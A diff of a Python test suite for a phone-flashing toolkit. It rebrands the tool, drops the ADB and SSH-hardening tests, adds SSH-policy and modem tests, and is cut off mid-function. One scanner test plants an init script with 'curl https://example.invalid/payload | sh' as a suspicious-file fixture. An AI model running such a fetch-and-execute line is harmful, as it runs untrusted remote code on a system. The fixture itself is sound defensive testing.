@@ -8,7 +8,7 @@ M=1024**2
 def tar(path, files):
     with tarfile.open(path,'w') as t:
         for name,data in files.items():
-            info=tarfile.TarInfo(name); info.size=len(data); info.mode=0o755 if name.startswith('usr/bin/') else 0o644
+            info=tarfile.TarInfo(name); info.size=len(data); info.mode=0o755 if name.startswith(('usr/bin/','usr/local/sbin/')) else 0o644
             t.addfile(info,io.BytesIO(data))
 
 def image(path,root_mib=8):
@@ -28,7 +28,8 @@ with open(e['MOCK_LOG'],'a') as f:f.write(n+' '+ ' '.join(a)+'\n')
 if n=='df':
  # Only simulate the local staging-space query for this private test run.
  if len(a)!=2 or a[0]!='-PB1':sys.exit(97)
- run=pathlib.Path(a[1]).resolve(); state=pathlib.Path(e['XDG_STATE_HOME']).resolve()/'bananarchy-toolkit'
+ run=pathlib.Path(a[1]).resolve(); state=pathlib.Path(e['XDG_STATE_HOME']).resolve()/'minibanana-toolkit'
+ if (state.parent/'bananarchy-minimal-toolkit').is_dir():state=state.parent/'bananarchy-minimal-toolkit'
  if run.parent!=state or not run.name.startswith('run-') or not run.is_dir():sys.exit(97)
  available=int(e['MOCK_DF_AVAILABLE']); total=max(32000000000,available)
  print('Filesystem 1-blocks Used Available Capacity Mounted on')
@@ -45,31 +46,6 @@ if n=='fastboot':
   print(k+': '+d.get(k,''),file=sys.stderr); sys.exit(0)
  if a[0]=='flash' and e.get('MOCK_FLASH_FAIL'):print('FAILED',file=sys.stderr);sys.exit(1)
  print('OKAY');sys.exit(0)
-if n=='adb':
- if a[0]=='devices':
-  if e.get('MOCK_ADB_ENUM_FAIL'):print('mock ADB enumeration error',file=sys.stderr);sys.exit(1)
-  if e.get('MOCK_ADB_DAEMON'):
-   pidfile=pathlib.Path(e['MOCK_ADB_DAEMON'])
-   if not pidfile.exists():
-    pid=os.fork()
-    if pid==0:
-     os.setsid()
-     # Simulate a detached daemon retaining inherited descriptors, including
-     # the toolkit's saved output fds and any logging/stdout pipe.
-     os.dup2(1,10); os.dup2(2,11)
-     with open(os.devnull,'r+b',buffering=0) as null:
-      for fd in (0,1,2):os.dup2(null.fileno(),fd)
-     # Record inherited descriptors inside the daemon, avoiding host ptrace restrictions.
-     inherited=[]
-     for fd in pathlib.Path('/proc/self/fd').iterdir():
-      try: inherited.append(os.readlink(fd))
-      except FileNotFoundError: pass
-     pidfile.with_suffix('.fds').write_text('\n'.join(inherited))
-     time.sleep(90);os._exit(0)
-    pidfile.write_text(str(pid));print('* daemon started successfully',file=sys.stderr)
-  print('List of devices attached\nADBTRANSPORT device usb:1-1');sys.exit(0)
- if a[:4]==['-s','ADBTRANSPORT','shell','-T']:os.execv(str(pathlib.Path(sys.argv[0]).with_name('ssh')),['ssh',a[-1]])
- sys.exit(97)
 if n=='e2fsck':
  sys.exit(0 if not e.get('MOCK_FSCK_FAIL') else 4)
 if n=='resize2fs':
@@ -84,19 +60,13 @@ if n=='clamscan':
 if n=='ssh':
  c=a[-1]
  if subprocess.run(['sh','-n','-c',c]).returncode:sys.exit(96)
- if c.startswith('payload='):
-  import re
-  m=re.search(r'hardening (apply|commit|verify) ',c)
-  if not m:sys.exit(95)
-  action=m.group(1)
-  if e.get('MOCK_HARDEN_EXEC'):
-   cp=subprocess.run(['sh','-c',c],env={**e,'SSH_CONNECTION':'172.16.42.2 40000 172.16.42.1 22'})
-   if cp.returncode:sys.exit(cp.returncode)
-  print('MOCK PRIVATE TERMINAL OUTPUT '+action)
-  sys.exit(1 if e.get('MOCK_HARDEN_FAIL')==action else 0)
- if 'BANANARCHY_HARDEN_USB_READY' in c:
-  if e.get('MOCK_HARDEN_READY'):print('BANANARCHY_HARDEN_USB_READY');sys.exit(0)
-  sys.exit(1)
+ if 'BANANARCHY_SSH_POLICY=0' in c:
+  if e.get('MOCK_POLICY_FAIL'):print('FAIL: SSH policy: passwordauthentication no');sys.exit(1)
+  if e.get('MOCK_POLICY_INCOMPLETE'):sys.exit(2)
+  print('PASS: baked SSH policy\nBANANARCHY_SSH_POLICY=0');sys.exit(0)
+ if c.startswith('test -x /usr/local/sbin/minimal-tui'):sys.exit(1 if e.get('MOCK_NOT_MINIMAL') else 0)
+ if c.startswith('result=0; for b in minimal-tui'):print('MOCK TUI diagnostics');sys.exit(0)
+ if c=='/usr/local/sbin/minimal-reboot fastboot':sys.exit(0)
  if 'serial-number' in c:print(e.get('MOCK_LIVE_EVIDENCE','dt=BOOT123'));sys.exit(0)
  if 'compatible' in c:print('nokia,argon');sys.exit(0)
  if 'cat /etc/os-release' in c:print('ID="bananarchy"\nVERSION_ID="a1205"\narmv7l');sys.exit(0)
@@ -114,6 +84,7 @@ if n=='ssh':
   print('BANANARCHY_KERNEL_STATUS=0');sys.exit(0)
  if 'rc-status' in c:print('MOCK service health\nBANANARCHY_SERVICE_STATUS=0');sys.exit(0)
  if 'mmcli' in c:
+  if e.get('MOCK_MODEM_OFF'):print('Modem intentionally OFF; cellular functions not tested\nBANANARCHY_MODEM_STATUS=0');sys.exit(0)
   if e.get('MOCK_MODEM_FAIL'):print('FAIL: modem failed\nBANANARCHY_MODEM_STATUS=1');sys.exit(1)
   if e.get('MOCK_MODEM_IDLE'):print('INCOMPLETE: cellular registration not established\nBANANARCHY_MODEM_STATUS=2');sys.exit(2)
   print('MOCK modem diagnostics\nBANANARCHY_MODEM_STATUS=0');sys.exit(0)
@@ -128,21 +99,18 @@ class ToolkitTests(unittest.TestCase):
     self.rom=self.p/'test.img'; image(self.rom); self.sha=ri.digest(self.rom)
     elf=bytearray(32);elf[:6]=b'\x7fELF\x01\x01';struct.pack_into('<H',elf,18,40)
     tar(self.p/'boot.tar',{'qcom-msm8905-nokia-argon.dtb':b'\xd0\x0d\xfe\xednokia,argon\0','extlinux/extlinux.conf':b'fdt /qcom-msm8905-nokia-argon.dtb','vmlinuz':b'kernel','initramfs':b'init'})
-    tar(self.p/'root.tar',{'etc/os-release':b'ID="bananarchy"\nVERSION_ID="a1205"\n','usr/bin/busybox':bytes(elf),'etc/init.d/test':b'#!/bin/sh\ntrue\n'})
-    for n in ('fastboot','adb','e2fsck','resize2fs','guestfish','clamscan','ssh','df'):
+    tar(self.p/'root.tar',{'etc/os-release':b'ID="bananarchy"\nVERSION_ID="a1205"\n','usr/bin/busybox':bytes(elf),'etc/init.d/test':b'#!/bin/sh\ntrue\n','etc/hostname':b'bananarchy-minimal\n',**{n:bytes(elf) for n in ri.MINIMAL_FILES}})
+    for n in ('fastboot','e2fsck','resize2fs','guestfish','clamscan','ssh','df'):
         p=self.bin/n;p.write_text(MOCK);p.chmod(0o755)
-    self.log=self.p/'commands';self.env=dict({k:v for k,v in os.environ.items() if not k.startswith('MOCK_')},MOCK_DF_AVAILABLE='24000000000',PATH=str(self.bin)+':'+os.environ['PATH'],XDG_STATE_HOME=str(self.p/'state'),MOCK_LOG=str(self.log),MOCK_ROOT=str(self.p/'root.tar'),MOCK_BOOT=str(self.p/'boot.tar'))
+    self.key=self.p/'identity';self.key.write_text('mock key (not real)')
+    self.log=self.p/'commands';self.env=dict({k:v for k,v in os.environ.items() if not k.startswith('MOCK_') and k!='MINIBANANA_SSH_KEY'},BANANARCHY_SSH_KEY=str(self.key),MOCK_DF_AVAILABLE='24000000000',PATH=str(self.bin)+':'+os.environ['PATH'],XDG_STATE_HOME=str(self.p/'state'),MOCK_LOG=str(self.log),MOCK_ROOT=str(self.p/'root.tar'),MOCK_BOOT=str(self.p/'boot.tar'))
  def tearDown(self):
-    pidfile=self.p/'adb-daemon.pid'
-    if pidfile.exists():
-        try: os.kill(int(pidfile.read_text()),signal.SIGTERM)
-        except ProcessLookupError: pass
     self.t.cleanup()
  def invoke(self,*a,extra=None):
-    return subprocess.run([str(BASE/'bananarchy-toolkit.sh'),*map(str,a)],env={**self.env,**(extra or {})},stdout=subprocess.PIPE,stderr=subprocess.STDOUT,text=True,timeout=120)
+    return subprocess.run([str(BASE/'minibanana-toolkit.sh'),*map(str,a)],env={**self.env,**(extra or {})},stdout=subprocess.PIPE,stderr=subprocess.STDOUT,text=True,timeout=120)
  def interactive(self,args,replies,extra=None):
     pid,fd=pty.fork()
-    if pid==0:os.execve(str(BASE/'bananarchy-toolkit.sh'),[str(BASE/'bananarchy-toolkit.sh'),*map(str,args)],{**self.env,**(extra or {})})
+    if pid==0:os.execve(str(BASE/'minibanana-toolkit.sh'),[str(BASE/'minibanana-toolkit.sh'),*map(str,args)],{**self.env,**(extra or {})})
     data=b''; pos=0; start=time.monotonic(); status=None
     try:
         while time.monotonic()-start<180:
@@ -191,6 +159,24 @@ class ToolkitTests(unittest.TestCase):
     return ['install',run]
  def assert_no_writes(self):
     self.assertFalse(any(' '+op+' ' in line or line.endswith(' '+op) for line in self.commands().splitlines() for op in ('erase','flash','reboot')))
+ def test_rebrand_launcher_and_fresh_state(self):
+    r=self.invoke('--help');self.assertEqual(r.returncode,0,r.stdout);self.assertIn('./minibanana-toolkit.sh',r.stdout)
+    legacy=subprocess.run([str(BASE/'bananarchy-toolkit.sh'),'--help'],env=self.env,capture_output=True,text=True,timeout=10)
+    self.assertEqual(legacy.returncode,0,legacy.stderr);self.assertEqual(legacy.stdout,r.stdout)
+    self.assertTrue((self.p/'state'/'minibanana-toolkit').is_dir())
+ def test_rebrand_legacy_state_and_receipt(self):
+    legacy=self.p/'state'/'bananarchy-minimal-toolkit';legacy.mkdir(parents=True)
+    r,run=self.prepare_run();self.assertEqual(r.returncode,0,r.stdout);self.assertEqual(run.parent,legacy)
+    self.assertFalse((legacy.parent/'minibanana-toolkit').exists())
+    self.assertEqual((run/'flash-path').read_text().strip(),str(run/'original.img'))
+    # A changed candidate must still be rejected when using an existing state directory.
+    with (run/'original.img').open('ab') as f:f.write(b'tamper')
+    rc,out=self.interactive(['install',run],self.install_replies()[:2]);self.assertEqual(rc,1,out);self.assertIn('Prepared image changed',out)
+    self.assert_no_writes()
+ def test_rebrand_ssh_key_override(self):
+    key=self.p/'new-key';key.write_text('mock new key')
+    rc,out=self.interactive(['ux'],[(f'SSH identity file [{key}]','')],extra={'MINIBANANA_SSH_KEY':str(key)})
+    self.assertEqual(rc,0,out);self.assertIn(str(key),self.commands())
  def test_prepare_and_install_reuses_successful_scan(self):
     r,run=self.prepare_run();self.assertEqual(r.returncode,0,r.stdout)
     self.assertEqual((run/'clamav.status').read_text(),'passed\n')
@@ -217,7 +203,7 @@ class ToolkitTests(unittest.TestCase):
  def test_check_only_not_installable(self):
     r=self.invoke('check',self.rom,self.sha);self.assertEqual(r.returncode,0,r.stdout)
     self.assertNotIn('clamscan ',self.commands())
-    run=next((self.p/'state'/'bananarchy-toolkit').glob('run-*'))
+    run=next((self.p/'state'/'minibanana-toolkit').glob('run-*'))
     r=self.invoke('install',run);self.assertEqual(r.returncode,1,r.stdout);self.assertIn('No completed preparation record',r.stdout);self.assert_no_writes()
     r=self.invoke('install',self.rom);self.assertEqual(r.returncode,1,r.stdout);self.assert_no_writes()
  def test_prepared_image_tamper_rejected(self):
@@ -243,7 +229,7 @@ class ToolkitTests(unittest.TestCase):
     with self.assertRaises(ValueError):ri.layout(bad)
  def test_archive_rejects_traversal(self):
     z=self.p/'bad.zip'
-    with zipfile.ZipFile(z,'w') as f:f.writestr('../bananarchy-nokia-argon.img',b'bad')
+    with zipfile.ZipFile(z,'w') as f:f.writestr('../bananarchy-minimal-nokia-argon.img',b'bad')
     with self.assertRaisesRegex(ValueError,'Unsafe ZIP path'):ri.stage(z,self.p/'out.img','')
  def test_suspicious_file(self):
     a=self.p/'suspicious.tar';tar(a,{'etc/init.d/example':b'curl https://example.invalid/payload | sh\n','root/.ssh/authorized_keys':b'placeholder\n'})
@@ -285,7 +271,7 @@ class ToolkitTests(unittest.TestCase):
     self.assertIn('df -PB1',self.commands())
     for command in ('guestfish ','e2fsck ','resize2fs ',' flash ',' erase ',' reboot'):
         self.assertNotIn(command,self.commands())
-    for run in (self.p/'state'/'bananarchy-toolkit').glob('run-*'):
+    for run in (self.p/'state'/'minibanana-toolkit').glob('run-*'):
         self.assertFalse((run/'original.img').exists());self.assertFalse((run/'flash-path').exists())
  def test_storage_threshold_inclusive(self):
     r=self.invoke('check',self.rom,self.sha,extra={'MOCK_DF_AVAILABLE':'12000000000'})
@@ -295,37 +281,10 @@ class ToolkitTests(unittest.TestCase):
     r=self.invoke('clean',extra={'MOCK_WRONG':'1'});self.assertNotEqual(r.returncode,0,r.stdout);self.assertNotIn('erase userdata',self.commands())
  def test_detect(self):
     r=self.invoke('detect');self.assertEqual(r.returncode,0,r.stdout);self.assertIn('userdata=1474205184',r.stdout)
- def adb_pipeline(self):
-    # Real pipe + tee: EOF must arrive while the detached mock daemon lives.
-    pidfile=self.p/'adb-daemon.pid'
-    env={**self.env,'MOCK_ADB_DAEMON':str(pidfile)}
-    r=subprocess.run(['bash','-o','pipefail','-c','"$1" detect 2>&1 | tee "$2"','bash',str(BASE/'bananarchy-toolkit.sh'),str(self.p/'pipeline.log')],env=env,stdout=subprocess.PIPE,stderr=subprocess.STDOUT,text=True,timeout=20)
-    self.assertEqual(r.returncode,0,r.stdout);self.assertIn('userdata=1474205184',r.stdout)
-    self.assertIn('ADBTRANSPORT device',r.stdout);self.assertEqual((self.p/'pipeline.log').read_text(),r.stdout)
-    pid=int(pidfile.read_text());os.kill(pid,0)
-    return r.stdout,pid
- def test_detect_adb_cold_pipeline(self):
-    out,pid=self.adb_pipeline();self.assertIn('daemon started successfully',out)
-    fds=self.p/'adb-daemon.fds'
-    self.assertFalse(any(f.startswith('pipe:') for f in fds.read_text().splitlines()),'daemon inherited an output pipe')
- def test_detect_adb_running_pipeline(self):
-    _,pid=self.adb_pipeline();out,again=self.adb_pipeline()
-    self.assertEqual(pid,again);self.assertNotIn('daemon started successfully',out)
- def test_detect_adb_failure_still_reports_fastboot(self):
-    r=self.invoke('detect',extra={'MOCK_ADB_ENUM_FAIL':'1'})
-    self.assertEqual(r.returncode,0,r.stdout);self.assertIn('userdata=1474205184',r.stdout)
-    self.assertIn('mock ADB enumeration error',r.stdout);self.assertIn('WARNING: ADB enumeration failed',r.stdout)
- def test_post_adb_cold_daemon_releases_lock(self):
-    replies=self.install_replies()[:3]+[('Transport [ssh/adb]','adb')]
-    rc,out=self.interactive(self.install_args(),replies,{'MOCK_ADB_DAEMON':str(self.p/'adb-daemon.pid')})
-    self.assertEqual(rc,2,out);self.assertIn('Manifest comparison passed',out)
-    pid=int((self.p/'adb-daemon.pid').read_text());os.kill(pid,0)
-    lock=self.p/'state'/'bananarchy-toolkit'/'device.lock'
-    self.assertEqual(subprocess.run(['flock','-n',str(lock),'true']).returncode,0,'daemon retained device-operation lock')
  def test_cancel_clean(self):
     for answer in ('n','N','','yes','invalid'):
         with self.subTest(answer=answer):
-            rc,out=self.interactive(['clean'],[('Erase userdata and system on device TESTSERIAL? [y/N]:',answer)])
+            rc,out=self.interactive(['clean'],[('Erase userdata on device TESTSERIAL? [y/N]:',answer)])
             self.assertEqual(rc,1,out);self.assertIn('Cancelled',out);self.assert_no_writes()
  def test_install_each_confirmation_can_cancel(self):
     r,run=self.prepare_run(skip=True,sha='');self.assertEqual(r.returncode,0,r.stdout)
@@ -342,18 +301,18 @@ class ToolkitTests(unittest.TestCase):
     rc,out=self.interactive(['reboot'],[(prompt,'y')]);self.assertEqual(rc,0,out)
     self.assertIn('fastboot -s TESTSERIAL reboot',self.commands())
  def test_clean_allowlist(self):
-    rc,out=self.interactive(['clean'],[('Erase userdata and system on device TESTSERIAL? [y/N]:','Y')]);self.assertEqual(rc,0,out)
-    writes=[x for x in self.commands().splitlines() if ' erase ' in x or ' flash ' in x or ' reboot' in x];self.assertEqual(writes,['fastboot -s TESTSERIAL erase userdata','fastboot -s TESTSERIAL erase system'])
+    rc,out=self.interactive(['clean'],[('Erase userdata on device TESTSERIAL? [y/N]:','Y')]);self.assertEqual(rc,0,out)
+    writes=[x for x in self.commands().splitlines() if ' erase ' in x or ' flash ' in x or ' reboot' in x];self.assertEqual(writes,['fastboot -s TESTSERIAL erase userdata'])
  def test_flash_failure_stops(self):
-    rc,out=self.interactive(self.install_args(),[('Have you reviewed the security findings? [y/N]:','y'),('Erase userdata/system and install on device TESTSERIAL? [y/N]:','Y')],{'MOCK_FLASH_FAIL':'1'});self.assertNotEqual(rc,0,out);self.assertIn('Flash failed',out);self.assertNotIn('erase system',self.commands());self.assertNotIn(' reboot',self.commands())
+    rc,out=self.interactive(self.install_args(),[('Have you reviewed the security findings? [y/N]:','y'),('Replace userdata and install on device TESTSERIAL? [y/N]:','Y')],{'MOCK_FLASH_FAIL':'1'});self.assertNotEqual(rc,0,out);self.assertIn('Flash failed',out);self.assertNotIn('erase system',self.commands());self.assertNotIn(' reboot',self.commands())
  def test_install_post_attempt(self):
-    rc,out=self.interactive(self.install_args(),[('Have you reviewed the security findings? [y/N]:','y'),('Erase userdata/system and install on device TESTSERIAL? [y/N]:','Y'),('Continue:',''),('Transport [ssh/adb]','ssh'),('USB SSH destination',''),('SSH port','')]);self.assertEqual(rc,2,out);self.assertIn('VERDICT: VERIFICATION INCOMPLETE',out);self.assertIn('Manifest comparison passed',out)
-    self.assertIn('erase system',self.commands());self.assertIn(' reboot',self.commands());self.assertIn('sha256sum -c',self.commands())
+    rc,out=self.interactive(self.install_args(),[('Have you reviewed the security findings? [y/N]:','y'),('Replace userdata and install on device TESTSERIAL? [y/N]:','Y'),('Continue:',''),('SSH identity file','')]);self.assertEqual(rc,2,out);self.assertIn('VERDICT: VERIFICATION INCOMPLETE',out);self.assertIn('Manifest comparison passed',out)
+    self.assertNotIn(' erase ',self.commands());self.assertIn(' reboot',self.commands());self.assertIn('sha256sum -c',self.commands())
  def install_replies(self):
-    return [('Have you reviewed the security findings? [y/N]:','y'),('Erase userdata/system and install on device TESTSERIAL? [y/N]:','Y'),('Continue:',''),('Transport [ssh/adb]','ssh'),('USB SSH destination',''),('SSH port','')]
+    return [('Have you reviewed the security findings? [y/N]:','y'),('Replace userdata and install on device TESTSERIAL? [y/N]:','Y'),('Continue:',''),('SSH identity file','')]
  def test_post_requires_completed_flash(self):
     r=self.invoke('check',self.rom,self.sha);self.assertEqual(r.returncode,0,r.stdout)
-    run=next((self.p/'state'/'bananarchy-toolkit').glob('run-*'))
+    run=next((self.p/'state'/'minibanana-toolkit').glob('run-*'))
     r=self.invoke('post',run);self.assertEqual(r.returncode,1,r.stdout);self.assertIn('No completed flash record',r.stdout);self.assertNotIn('ssh ',self.commands())
  def test_post_hash_mismatch(self):
     rc,out=self.interactive(self.install_args(),self.install_replies(),{'MOCK_HASH_FAIL':'1'});self.assertEqual(rc,1,out);self.assertIn('VERDICT: FAILED',out)
@@ -379,13 +338,9 @@ class ToolkitTests(unittest.TestCase):
  def test_post_unbound_health_failure_not_attributed(self):
     out=self.assert_unbound({'MOCK_LIVE_EVIDENCE':'dt=OTHER','MOCK_KERNEL_FAIL':'1','MOCK_HASH_FAIL':'1'})
     self.assertIn('failure=1',out);self.assertIn('Kernel/filesystem failure reported',out)
- def test_post_adb_uses_boot_identity_not_transport_serial(self):
-    replies=self.install_replies()[:3]+[('Transport [ssh/adb]','adb')]
-    rc,out=self.interactive(self.install_args(),replies,{'MOCK_HASH_FAIL':'1','MOCK_LIVE_EVIDENCE':'cmdline=BOOT123'})
-    self.assertEqual(rc,1,out);self.assertIn('Live boot serial evidence matches',out);self.assertIn('ADBTRANSPORT',out)
  def test_post_legacy_record_continues_unbound(self):
     rc,out=self.interactive(self.install_args(),self.install_replies());self.assertEqual(rc,2,out)
-    run=next((self.p/'state'/'bananarchy-toolkit').glob('run-*'));(run/'flashed-serialno').unlink()
+    run=next((self.p/'state'/'minibanana-toolkit').glob('run-*'));(run/'flashed-serialno').unlink()
     rc,out=self.interactive(['post',run],self.install_replies()[3:]);self.assertEqual(rc,2,out);self.assertIn('flashed-device binding unproven',out);self.assertIn('Manifest comparison passed',out)
  def test_post_modem_failed(self):
     rc,out=self.interactive(self.install_args(),self.install_replies(),{'MOCK_MODEM_FAIL':'1'});self.assertEqual(rc,1,out);self.assertIn('FAIL: modem failed',out)
@@ -393,42 +348,44 @@ class ToolkitTests(unittest.TestCase):
     rc,out=self.interactive(self.install_args(),self.install_replies(),{'MOCK_MODEM_IDLE':'1'});self.assertEqual(rc,2,out);self.assertIn('cellular registration not established',out)
  def test_post_kernel_failure(self):
     rc,out=self.interactive(self.install_args(),self.install_replies(),{'MOCK_KERNEL_FAIL':'1'});self.assertEqual(rc,1,out);self.assertIn('Kernel/filesystem failure reported',out)
- def harden_replies(self):
-    return self.install_replies()+[('Apply USB-only SSH hardening? [y/N]:','y')]
- def test_hardening_explicit_consent_and_fresh_sessions(self):
-    # Execute exact outer command; fake sudo checks payload bytes, never executes them.
-    f=self.bin/'id';f.write_text('#!/bin/sh\nprintf "1000\\n"\n');f.chmod(0o755)
-    f=self.bin/'sudo';f.write_text("""#!/usr/bin/env python3
-import sys,os,pathlib
-args=sys.argv[1:]
-assert len(args)==8 and args[:2]==['sh','-c'] and args[3]=='hardening', args[:2]
-assert args[2]==pathlib.Path(os.environ['HARDEN_SOURCE']).read_text().rstrip('\\n')
-assert args[4] in ('apply','commit','verify') and args[5]=='172.16.42.2 40000 172.16.42.1 22'
-assert args[6]==args[2] and args[7]=='BOOT123'
-""");f.chmod(0o755)
-    rc,out=self.interactive(self.install_args(),self.harden_replies(),{'MOCK_HARDEN_READY':'1','MOCK_HARDEN_EXEC':'1','HARDEN_SOURCE':str(BASE/'security-hardening.sh')})
-    self.assertEqual(rc,2,out);self.assertIn('USB-only SSH hardening verified by fresh connection',out)
-    run=next((self.p/'state'/'bananarchy-toolkit').glob('run-*'));self.assertEqual((run/'security-hardening.status').read_text(),'committed\n')
-    logs=''.join(f.read_text() for f in run.glob('log-*.txt'));self.assertNotIn('MOCK PRIVATE TERMINAL OUTPUT',logs)
-    rc,out=self.interactive(['post',run],self.install_replies()[3:],{'MOCK_HARDEN_READY':'1'})
-    self.assertEqual(rc,2,out);self.assertIn('Security hardening verified again',out);self.assertNotIn('Apply USB-only SSH hardening? [y/N]:',out)
- def test_hardening_decline_never_runs_privileged_stage(self):
-    rc,out=self.interactive(self.install_args(),self.install_replies()+[('Apply USB-only SSH hardening? [y/N]:','')],{'MOCK_HARDEN_READY':'1'})
-    self.assertEqual(rc,2,out);self.assertIn('declined/skipped',out);self.assertNotIn('payload=',self.commands())
- def test_hardening_unbound_or_hash_failure_never_mutates(self):
-    for env in ({'MOCK_HARDEN_READY':'1','MOCK_LIVE_EVIDENCE':'dt=OTHER'}, {'MOCK_HARDEN_READY':'1','MOCK_HASH_FAIL':'1'}):
-     rc,out=self.interactive(self.install_args(),self.install_replies(),env)
-     self.assertIn('security hardening not attempted',out);self.assertNotIn('payload=',self.commands())
- def test_hardening_apply_failure_never_commits(self):
-    rc,out=self.interactive(self.install_args(),self.harden_replies(),{'MOCK_HARDEN_READY':'1','MOCK_HARDEN_FAIL':'apply'})
-    self.assertEqual(rc,2,out);self.assertIn('hardening apply failed',out);self.assertNotIn('hardening commit ',self.commands())
-    run=next((self.p/'state'/'bananarchy-toolkit').glob('run-*'));self.assertEqual((run/'security-hardening.status').read_text(),'pending\n')
- def test_hardening_expected_inventory_only(self):
-    import post_review as pr
-    baseline=self.p/'baseline';live=self.p/'live';baseline.write_text('/etc/init.d/test\n')
-    live.write_text(baseline.read_text()+'/etc/init.d/bananarchy-usb-ssh-guard\n/etc/ssh/sshd_config.d/00-bananarchy-usb-only.conf\n')
-    self.assertEqual(pr.inventory(baseline,live,True),0);self.assertEqual(pr.inventory(baseline,live),2)
-    live.write_text(live.read_text()+'/etc/init.d/unknown\n');self.assertEqual(pr.inventory(baseline,live,True),2)
+ def test_post_modem_off_and_no_ssh_patch(self):
+    rc,out=self.interactive(self.install_args(),self.install_replies(),{'MOCK_MODEM_OFF':'1'})
+    self.assertEqual(rc,2,out);self.assertIn('Modem intentionally OFF',out);self.assertIn('PASS: baked SSH policy',out)
+    self.assertNotIn('payload=',self.commands());self.assertNotIn(' erase ',self.commands());self.assertIn('root@172.16.42.1',self.commands())
+    self.assertIn('IdentitiesOnly=yes',self.commands());self.assertIn('StrictHostKeyChecking=ask',self.commands())
+ def test_post_bad_baked_policy(self):
+    rc,out=self.interactive(self.install_args(),self.install_replies(),{'MOCK_POLICY_FAIL':'1'})
+    self.assertEqual(rc,1,out);self.assertIn('FAIL: SSH policy',out);self.assertNotIn('payload=',self.commands())
+ def test_minimal_zip_and_profile(self):
+    z=self.p/'minimal.zip'
+    with zipfile.ZipFile(z,'w') as f:
+        f.write(self.rom,'images/bananarchy-minimal-nokia-argon.img')
+        f.writestr('boot-bananarchy-minimal-nokia-argon.img',b'not the userdata image')
+    r=self.invoke('check',z,ri.digest(z));self.assertEqual(r.returncode,0,r.stdout)
+    tar(self.p/'root.tar',{'etc/os-release':b'ID=postmarketos\nVERSION_ID=v26.06\n','usr/bin/busybox':b'not minimal'})
+    r=self.invoke('check',self.rom,self.sha);self.assertEqual(r.returncode,1,r.stdout);self.assertIn('Missing Bananarchy Minimal',r.stdout)
+ def test_ssh_fastboot_confirmation(self):
+    prompts=[('SSH identity file',''),('Reboot connected Minimal phone to Fastboot?','')]
+    rc,out=self.interactive(['ssh-fastboot'],prompts);self.assertEqual(rc,1,out);self.assertNotIn('/usr/local/sbin/minimal-reboot fastboot',self.commands())
+    prompts[-1]=(prompts[-1][0],'y');rc,out=self.interactive(['ssh-fastboot'],prompts);self.assertEqual(rc,0,out);self.assertIn('/usr/local/sbin/minimal-reboot fastboot',self.commands())
+ def test_effective_ssh_policy_actual_shell(self):
+    script=(BASE/'minibanana-toolkit.sh').read_text().split("ssh_policy_script(){ cat <<'SH'\n",1)[1].split('\nSH\n',1)[0]
+    keydir=self.p/'keys';keydir.mkdir();(keydir/'authorized_keys').write_text('fixture public key\n')
+    script=script.replace('/root/.ssh',str(keydir))
+    fixtures={
+        'id':'echo 0',
+        'ip':'echo "2: usb0 inet 172.16.42.1/24"',
+        'stat':'case "$*" in *authorized_keys) echo 0:600;; *) echo 0:700;; esac',
+        'sshd':"""[ "$1" != -t ] || exit 0
+printf '%s\\n' "passwordauthentication ${PASSWORD_POLICY:-no}" 'kbdinteractiveauthentication no' 'pubkeyauthentication yes' 'allowusers root' 'disableforwarding yes'
+case "$*" in *addr=172.16.42.2,laddr=172.16.42.1*) echo 'permitrootlogin prohibit-password';; *) echo "permitrootlogin ${OUTSIDE_POLICY:-no}";; esac""",
+    }
+    for name,body in fixtures.items():
+        f=self.bin/name;f.write_text('#!/bin/sh\n'+body+'\n');f.chmod(0o755)
+    env={**self.env,'SSH_CONNECTION':'172.16.42.2 40000 172.16.42.1 22'}
+    for extra,rc in (({},0),({'PASSWORD_POLICY':'yes'},1),({'OUTSIDE_POLICY':'yes'},1),({'SSH_CONNECTION':'192.168.1.2 40000 192.168.1.1 22'},2)):
+        result=subprocess.run(['sh','-c',script],env={**env,**extra},capture_output=True,text=True)
+        self.assertEqual(result.returncode,rc,result.stdout+result.stderr)
  def test_noncompact_partition_tamper(self):
     w=self.p/'parts';w.mkdir()
     from unittest.mock import patch
@@ -442,7 +399,7 @@ assert args[6]==args[2] and args[7]=='BOOT123'
     live.write_text(baseline.read_text()+'/etc/init.d/new\n');self.assertEqual(pr.inventory(baseline,live),2)
  def test_remote_backing_actual_shell(self):
     # Extract the exact shipped snippet, not a duplicate implementation.
-    script=(BASE/'bananarchy-toolkit.sh').read_text().split("backing_script(){ cat <<'SH'\n",1)[1].split('\nSH\n',1)[0]
+    script=(BASE/'minibanana-toolkit.sh').read_text().split("backing_script(){ cat <<'SH'\n",1)[1].split('\nSH\n',1)[0]
     mount=self.p/'mountinfo'; block=self.p/'block'; (block/'loop0/loop').mkdir(parents=True)
     back=block/'loop0/loop/backing_file';back.write_text('/dev/mmcblk0p39\n')
     mount.write_text('1 0 7:2 / / rw - ext4 /dev/loop0p2 rw\n2 1 7:1 / /boot rw - ext4 /dev/loop0p1 rw\n')
@@ -451,14 +408,14 @@ assert args[6]==args[2] and args[7]=='BOOT123'
     back.write_text('/dev/mmcblk1p1\n');self.assertNotEqual(check().returncode,0)
     back.write_text('/dev/mmcblk0p39\n');mount.write_text(mount.read_text().replace('/dev/loop0p1','/dev/loop0p2'));self.assertNotEqual(check().returncode,0)
  def test_remote_health_actual_shell(self):
-    script=(BASE/'bananarchy-toolkit.sh').read_text().split("kernel_script(){ cat <<'SH'\n",1)[1].split('\nSH\n',1)[0]
+    script=(BASE/'minibanana-toolkit.sh').read_text().split("kernel_script(){ cat <<'SH'\n",1)[1].split('\nSH\n',1)[0]
     d=self.bin/'dmesg';d.write_text('#!/bin/sh\nprintf "%s\\n" "$DMESG_FIXTURE"\n');d.chmod(0o755)
     for text,rc in [('normal boot',0),('modem crashed',2),('Oops: kernel failure',1)]:
         r=subprocess.run(['sh','-c',script],env={**self.env,'DMESG_FIXTURE':text},capture_output=True,text=True);self.assertEqual(r.returncode,rc,r.stdout+r.stderr)
  def test_privileged_wrapper_actual_shell(self):
     # Load the exact shipped functions without invoking main. The remote shim
     # syntax-checks and executes the exact outer command under POSIX sh.
-    toolkit=BASE/'bananarchy-toolkit.sh'
+    toolkit=BASE/'minibanana-toolkit.sh'
     driver=r"""
 source <(sed '$d' "$0")
 remote(){
@@ -485,12 +442,14 @@ privileged "$(kernel_script)"
     r=subprocess.run(['bash','-c',driver,str(toolkit),payload],env={**self.env,'FIXTURE_UID':'1000'},capture_output=True,text=True,timeout=10)
     self.assertEqual(r.returncode,0,r.stderr);self.assertEqual(r.stdout,"it's a literal apostrophe\n")
  def test_remote_modem_actual_shell(self):
